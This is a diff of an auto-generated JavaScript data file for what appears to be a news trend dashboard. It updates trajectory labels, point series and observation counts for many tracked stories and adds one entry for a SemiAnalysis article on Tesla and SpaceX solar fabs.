@@ -1,6 +1,6 @@
 // 自动生成，请勿手工编辑。
 window.DATA = {
- "generated_at": "2026-12-20 10:11",
+ "generated_at": "2026-12-20 13:12",
  "recent_days": 7,
  "industries": [
   {
@@ -44,16 +44,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "surge",
       "points": [
+       24,
        1
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 1,
+      "source_count": 2,
       "languages": [
        "en"
       ],
@@ -98,11 +99,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       2,
        2
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -152,16 +154,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "surge",
       "points": [
+       35,
        3
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 1,
+      "source_count": 2,
       "languages": [
        "en"
       ],
@@ -206,16 +209,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "surge",
       "points": [
+       36,
        4
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 1,
+      "source_count": 2,
       "languages": [
        "en"
       ],
@@ -260,11 +264,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       5,
        5
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -317,9 +322,10 @@ window.DATA = {
       "label": "surge",
       "points": [
        66,
+       37,
        6
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -369,11 +375,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       7,
        7
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -423,11 +430,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       8,
        8
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -477,11 +485,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       9,
        9
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -531,12 +540,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
+       10,
        10
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -586,13 +596,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        2,
+       11,
        11
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -642,13 +653,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        2,
        3,
+       12,
        12
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -698,11 +710,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       13,
        13
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -752,15 +765,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        1,
        3,
        4,
+       14,
        14
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -823,15 +837,15 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "zombie",
       "points": [
-       4,
        9,
        7,
        2,
        2,
        4,
        5,
+       15,
        15
       ],
       "observations": 24,
@@ -847,7 +861,7 @@ window.DATA = {
       "agenda_layers": [
        "media"
       ],
-      "time_windows": 19
+      "time_windows": 18
      }
     },
     {
@@ -885,11 +899,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       16,
        16
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -939,16 +954,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "surge",
       "points": [
+       64,
        17
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 1,
+      "source_count": 2,
       "languages": [
        "en"
       ],
@@ -993,11 +1009,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       18,
        18
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -1048,15 +1065,15 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "rebound",
+      "label": "steady",
       "points": [
-       38,
        18,
        29,
        5,
        7,
        20,
        24,
+       19,
        19
       ],
       "observations": 24,
@@ -1072,7 +1089,7 @@ window.DATA = {
       "agenda_layers": [
        "media"
       ],
-      "time_windows": 19
+      "time_windows": 18
      }
     },
     {
@@ -1110,15 +1127,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "steady",
       "points": [
        28,
        37,
        39,
        50,
+       20,
        20
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1168,15 +1186,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "steady",
       "points": [
        34,
        41,
        42,
        53,
+       21,
        21
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1226,15 +1245,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "steady",
       "points": [
        38,
        44,
        45,
        56,
+       22,
        22
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1286,16 +1306,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        9,
        6,
        6,
        8,
        9,
+       23,
        23
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1796837146
      },
      "resonance": {
@@ -1345,15 +1366,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        7,
        7,
        9,
        10,
+       24,
        24
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1403,15 +1425,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        8,
        8,
        10,
        12,
+       25,
        25
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1461,15 +1484,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        9,
        9,
        11,
        13,
+       26,
        26
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1519,15 +1543,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        10,
        10,
        12,
        14,
+       27,
        27
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1577,15 +1602,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        11,
        11,
        13,
        15,
+       28,
        28
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1635,15 +1661,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        12,
        12,
        14,
        16,
+       29,
        29
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1693,15 +1720,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        14,
        14,
        17,
        19,
+       30,
        30
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1751,16 +1779,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        18,
        15,
        16,
        18,
        20,
+       31,
        31
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -1810,16 +1839,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        2,
        16,
        17,
        19,
        21,
+       32,
        32
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -1869,16 +1899,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        3,
        17,
        18,
        20,
        22,
+       33,
        33
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -1928,15 +1959,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        18,
        19,
        21,
        23,
+       34,
        34
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -1986,16 +2018,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        4,
        19,
        20,
        22,
        24,
+       35,
        35
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -2045,7 +2078,7 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        5,
@@ -2053,9 +2086,10 @@ window.DATA = {
        24,
        26,
        28,
+       36,
        36
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -2105,15 +2139,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        25,
        26,
        28,
        30,
+       37,
        37
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -2163,15 +2198,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        26,
        27,
        29,
        31,
+       38,
        38
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -2221,18 +2257,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       1,
        4,
        9,
        28,
        29,
        30,
        32,
+       39,
        39
       ],
-      "observations": 8,
+      "observations": 9,
       "first_seen": 1797571888
      },
      "resonance": {
@@ -2282,15 +2318,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        41,
        35,
        36,
        37,
+       40,
        40
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -2340,15 +2377,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        42,
        36,
        37,
        38,
+       41,
        41
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -2398,15 +2436,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        43,
        37,
        38,
        39,
+       42,
        42
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -2456,16 +2495,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        22,
        44,
        38,
        39,
        40,
+       43,
        43
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -2517,16 +2557,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       12,
        17,
        28,
        47,
        41,
        42,
        43,
+       44,
        44
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -2578,16 +2618,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       15,
        20,
        31,
        48,
        42,
        43,
        44,
+       45,
        45
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -2639,16 +2679,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       17,
        22,
        33,
        49,
        43,
        44,
        45,
+       46,
        46
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -2700,16 +2740,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       19,
        24,
        35,
        51,
        45,
        45,
        46,
+       47,
        47
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -2761,16 +2801,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       27,
        32,
        42,
        52,
        46,
        46,
        47,
+       48,
        48
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797503855
      },
      "resonance": {
@@ -2823,15 +2863,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        38,
-       38,
        47,
        53,
        47,
        47,
        48,
+       49,
        49
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -2884,15 +2924,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        39,
-       39,
        48,
        54,
        48,
        48,
        49,
+       50,
        50
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -2945,15 +2985,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        41,
-       41,
        49,
        55,
        49,
        49,
        50,
+       51,
        51
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797477985
      },
      "resonance": {
@@ -3005,16 +3045,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       44,
        42,
        52,
        56,
        50,
        52,
        53,
+       52,
        52
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -3066,16 +3106,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       45,
        43,
        53,
        57,
        51,
        53,
        54,
+       53,
        53
       ],
-      "observations": 15,
+      "observations": 16,
       "first_seen": 1797432967
      },
      "resonance": {
@@ -3127,16 +3167,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       46,
        44,
        54,
        58,
        52,
        54,
        55,
+       54,
        54
       ],
-      "observations": 15,
+      "observations": 16,
       "first_seen": 1797432967
      },
      "resonance": {
@@ -3188,16 +3228,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       51,
        49,
        58,
        60,
        54,
        56,
        56,
+       55,
        55
       ],
-      "observations": 19,
+      "observations": 20,
       "first_seen": 1797378811
      },
      "resonance": {
@@ -3247,18 +3287,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "steady",
       "points": [
-       58,
        53,
        65,
        61,
        55,
        60,
        60,
+       56,
        56
       ],
-      "observations": 21,
+      "observations": 22,
       "first_seen": 1797353838
      },
      "resonance": {
@@ -3308,18 +3348,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "steady",
       "points": [
-       59,
        54,
        66,
        62,
        56,
        61,
        61,
+       57,
        57
       ],
-      "observations": 21,
+      "observations": 22,
       "first_seen": 1797353838
      },
      "resonance": {
@@ -3369,18 +3409,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "steady",
       "points": [
-       61,
        56,
        67,
        63,
        57,
        62,
        62,
+       58,
        58
       ],
-      "observations": 22,
+      "observations": 23,
       "first_seen": 1797306274
      },
      "resonance": {
@@ -3430,18 +3470,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "steady",
       "points": [
-       62,
        57,
        68,
        64,
        58,
        63,
        63,
+       59,
        59
       ],
-      "observations": 22,
+      "observations": 23,
       "first_seen": 1797306274
      },
      "resonance": {
@@ -3491,18 +3531,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "steady",
       "points": [
-       63,
        58,
        69,
        65,
        59,
        64,
        64,
+       60,
        60
       ],
-      "observations": 22,
+      "observations": 23,
       "first_seen": 1797306274
      },
      "resonance": {
@@ -3560,11 +3600,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       1,
        1
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -3615,11 +3656,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       2,
        2
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -3669,11 +3711,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       3,
        3
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -3723,11 +3766,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       4,
        4
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -3778,11 +3822,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       5,
        5
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -3835,11 +3880,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       6,
        6
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -3895,9 +3941,10 @@ window.DATA = {
        7,
        7,
        7,
+       7,
        7
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -3955,9 +4002,10 @@ window.DATA = {
        8,
        8,
        8,
+       8,
        8
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4013,9 +4061,10 @@ window.DATA = {
        9,
        9,
        9,
+       9,
        9
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4071,9 +4120,10 @@ window.DATA = {
        10,
        10,
        10,
+       10,
        10
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4129,9 +4179,10 @@ window.DATA = {
        11,
        11,
        11,
+       11,
        11
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4187,9 +4238,10 @@ window.DATA = {
        12,
        12,
        12,
+       12,
        12
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4245,9 +4297,10 @@ window.DATA = {
        13,
        13,
        13,
+       13,
        13
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4303,9 +4356,10 @@ window.DATA = {
        14,
        14,
        14,
+       14,
        14
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4361,9 +4415,10 @@ window.DATA = {
        15,
        15,
        15,
+       15,
        15
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4421,9 +4476,10 @@ window.DATA = {
        16,
        16,
        16,
+       16,
        16
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4479,9 +4535,10 @@ window.DATA = {
        17,
        17,
        17,
+       17,
        17
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4537,9 +4594,10 @@ window.DATA = {
        18,
        18,
        18,
+       18,
        18
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4594,9 +4652,10 @@ window.DATA = {
        19,
        19,
        19,
+       19,
        19
       ],
-      "observations": 4,
+      "observations": 5,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4653,9 +4712,10 @@ window.DATA = {
        20,
        20,
        19,
+       20,
        20
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4711,9 +4771,10 @@ window.DATA = {
        21,
        21,
        20,
+       21,
        21
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4773,9 +4834,10 @@ window.DATA = {
        22,
        22,
        21,
+       22,
        22
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -4833,9 +4895,10 @@ window.DATA = {
        23,
        23,
        22,
+       23,
        23
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -4893,9 +4956,10 @@ window.DATA = {
        24,
        24,
        23,
+       24,
        24
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -4954,9 +5018,10 @@ window.DATA = {
        25,
        25,
        25,
+       25,
        25
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -5013,9 +5078,10 @@ window.DATA = {
        26,
        26,
        26,
+       26,
        26
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -5072,9 +5138,10 @@ window.DATA = {
        27,
        27,
        27,
+       27,
        27
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -5131,9 +5198,10 @@ window.DATA = {
        28,
        28,
        28,
+       28,
        28
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -5192,9 +5260,10 @@ window.DATA = {
        29,
        29,
        29,
+       29,
        29
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -5244,15 +5313,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        30,
        30,
        30,
        24,
+       30,
        30
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -5302,18 +5372,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       7,
        17,
        17,
        31,
        31,
        31,
        25,
+       31,
        31
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -5363,18 +5433,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       8,
        18,
        18,
        32,
        32,
        32,
        26,
+       32,
        32
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -5426,18 +5496,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       9,
        19,
        19,
        33,
        33,
        33,
        27,
+       33,
        33
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -5487,18 +5557,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       10,
        20,
        20,
        34,
        34,
        34,
        28,
+       34,
        34
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -5549,18 +5619,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       11,
        21,
        21,
        35,
        35,
        35,
        29,
+       35,
        35
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -5612,18 +5682,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       12,
        22,
        22,
        36,
        36,
        36,
        30,
+       36,
        36
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -5636,6 +5706,62 @@ window.DATA = {
        "industry"
       ],
       "time_windows": 7
+     }
+    },
+    {
+     "title": "Ingot We Trust: Musk’s Moves Towards U.S. Solar Supremacy",
+     "url": "https://newsletter.semianalysis.com/p/ingot-we-trust-musks-moves-towards",
+     "time": "12-17 23:05",
+     "ts": 1797519916,
+     "summary": "How ChipBook data led us to Tesla's Fort Bend and SpaceX's Bastrop solar fabs, why the tools arrived years early, the HJT and TOPCon split, and what 2,102 crystal pullers mean in gigawatts and land",
+     "source": "SemiAnalysis",
+     "agenda_layer": "industry",
+     "language": "en",
+     "id": "5d7077e899b2",
+     "keywords_zh": [
+      "半导体 / 芯片"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:5d7077e899b2",
+     "cluster_size": 1,
+     "sources": [
+      "SemiAnalysis"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "industry"
+     ],
+     "cluster_urls": [
+      {
+       "source": "SemiAnalysis",
+       "title": "Ingot We Trust: Musk’s Moves Towards U.S. Solar Supremacy",
+       "url": "https://newsletter.semianalysis.com/p/ingot-we-trust-musks-moves-towards"
+      }
+     ],
+     "trajectory": {
+      "label": "rebound",
+      "points": [
+       16,
+       23,
+       37
+      ],
+      "observations": 3,
+      "first_seen": 1797561452
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "industry"
+      ],
+      "time_windows": 3
      }
     },
     {
@@ -5673,18 +5799,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       13,
        23,
        24,
        37,
        37,
        37,
        31,
-       37
+       37,
+       38
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -5735,18 +5861,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       16,
        26,
        27,
        38,
        38,
        38,
        32,
-       38
+       38,
+       39
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -5798,18 +5924,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       19,
        28,
        29,
        39,
        39,
        39,
        33,
-       39
+       39,
+       40
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -5859,18 +5985,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       28,
        36,
        37,
        40,
        40,
        40,
        34,
-       40
+       40,
+       41
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797503855
      },
      "resonance": {
@@ -5920,18 +6046,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       31,
        39,
        40,
        41,
        41,
        41,
        35,
-       41
+       41,
+       42
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -5981,18 +6107,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       33,
        40,
        41,
        42,
        42,
        42,
        36,
-       42
+       42,
+       43
       ],
-      "observations": 20,
+      "observations": 21,
       "first_seen": 1797363397
      },
      "resonance": {
@@ -6042,18 +6168,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
-       34,
        41,
        42,
        43,
        43,
        43,
        37,
-       43
+       43,
+       44
       ],
-      "observations": 21,
+      "observations": 22,
       "first_seen": 1797353838
      },
      "resonance": {
@@ -6111,11 +6237,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       1,
        1
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -6165,11 +6292,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       2,
        2
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -6219,11 +6347,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       3,
        3
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -6273,11 +6402,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       4,
        4
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -6328,11 +6458,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       5,
        5
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
